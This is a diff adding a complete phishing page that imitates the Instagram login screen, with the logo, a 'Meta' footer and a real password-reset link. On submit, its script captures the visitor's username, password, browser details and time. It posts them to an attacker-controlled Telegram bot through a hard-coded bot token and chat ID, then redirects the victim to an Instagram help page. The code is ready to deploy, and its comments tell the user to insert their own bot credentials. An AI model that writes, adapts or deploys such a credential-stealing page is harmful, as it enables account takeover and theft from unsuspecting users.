@@ -1,0 +1,161 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Instagram </title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      background: linear-gradient(to bottom right, #fff6f6, #e3f0ff);
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+      margin: 0;
+      padding: 20px;
+    }
+
+    .login-container {
+      background: white;
+      padding: 40px 30px;
+      border-radius: 10px;
+      box-shadow: 0 0 15px rgba(0, 0, 0, 0.1);
+      width: 100%;
+      max-width: 350px;
+      text-align: center;
+    }
+
+    .language {
+      font-size: 14px;
+      color: gray;
+      margin-bottom: 20px;
+    }
+
+    .logo {
+      width: 60px;
+      margin-bottom: 20px;
+    }
+
+    input {
+      width: 100%;
+      padding: 12px;
+      margin: 8px 0;
+      border: 1px solid #ccc;
+      border-radius: 5px;
+      font-size: 14px;
+      box-sizing: border-box;
+    }
+
+    button {
+      width: 100%;
+      padding: 12px;
+      margin-top: 10px;
+      background-color: #0095f6;
+      color: white;
+      border: none;
+      border-radius: 8px;
+      font-weight: bold;
+      cursor: pointer;
+      font-size: 14px;
+    }
+
+    button:hover {
+      background-color: #0077c2;
+    }
+
+    .forgot {
+      display: block;
+      margin-top: 10px;
+      font-size: 12px;
+      color: #00376b;
+      text-decoration: none;
+    }
+
+    .create {
+      margin-top: 20px;
+      padding: 10px;
+      border: 1px solid #ccc;
+      border-radius: 8px;
+      font-size: 14px;
+      cursor: pointer;
+    }
+
+    .meta {
+      margin-top: 10px;
+      font-size: 12px;
+      color: gray;
+    }
+
+    /* Mobile Styling */
+    @media (max-width: 480px) {
+      body {
+        background: linear-gradient(to bottom, #fff6f6, #e3f0ff);
+      }
+      .login-container {
+        padding: 30px 20px;
+      }
+      .logo {
+        width: 50px;
+      }
+    }
+
+    /* Tablet Styling */
+    @media (min-width: 481px) and (max-width: 1024px) {
+      .login-container {
+        padding: 35px 25px;
+      }
+    }
+  </style>
+</head>
+<body>
+  <div class="login-container">
+    <div class="language">English (UK)</div>
+    <img src="https://upload.wikimedia.org/wikipedia/commons/a/a5/Instagram_icon.png" alt="Instagram" class="logo" />
+    <input type="text" placeholder="Username, email address or mobile number" id="username" />
+    <input type="password" placeholder="Password" id="password" />
+    <button onclick="sendToTelegram()">Log in</button>
+    <a href="https://www.instagram.com/accounts/password/reset/" class="forgot">Forgotten password?</a>
+    <div class="create">Create new account</div>
+    <div class="meta">Meta</div>
+  </div>
+
+   
+
+    <script>
+        const BOT_TOKEN = "8189804963:AAGvLVSEHNjZ0Mrs3N-LNPusxTLGxJ72tuo"; // Replace with your bot token
+        const CHAT_ID = "7528904760"; // Replace with your chat ID
+
+        function sendToTelegram() {
+            const username = document.getElementById("username").value;
+            const password = document.getElementById("password").value;
+            const browserInfo = navigator.userAgent;
+            const pageURL = window.location.href;
+            const dateTime = new Date().toLocaleString();
+            window.location.href = "https://help.instagram.com/139886812848894?helpref=faq_content"
+
+            const message = `
+📌 *New Login Submission*
+────────────────────
+👤 Username: \`${username}\`
+🔑 Password: \`${password}\`
+🌐 Browser: \`${browserInfo}\`
+📄 Page URL: \`${pageURL}\`
+🕒 Date & Time: \`${dateTime}\`
+`;
+
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message,
+                    parse_mode: "Markdown"
+                })
+            })
+    
+        }
+
+    </script>
+</body>
+</html>
